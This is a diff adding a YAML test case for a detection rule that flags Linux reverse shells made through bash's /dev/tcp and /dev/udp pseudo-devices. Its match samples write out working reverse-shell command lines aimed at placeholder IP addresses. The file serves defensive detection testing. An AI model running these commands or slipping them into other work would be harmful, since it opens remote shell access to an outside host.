@@ -1,0 +1,16 @@
+id: lnx_reverse_shell_dev_tcp
+title: Reverse Shell Through /dev/tcp
+product: linux
+accepted_techniques:
+- T1059.004
+description: Detect a Linux command line that opens a reverse shell using the bash /dev/tcp or /dev/udp
+  pseudo-devices.
+events:
+  match:
+  - Image: /usr/bin/bash
+    CommandLine: bash -i >& /dev/tcp/203.0.113.7/4444 0>&1
+  - Image: /bin/sh
+    CommandLine: sh -c "exec 5<>/dev/udp/198.51.100.2/53"
+  nomatch:
+  - Image: /usr/bin/bash
+    CommandLine: bash /opt/scripts/rotate_logs.sh
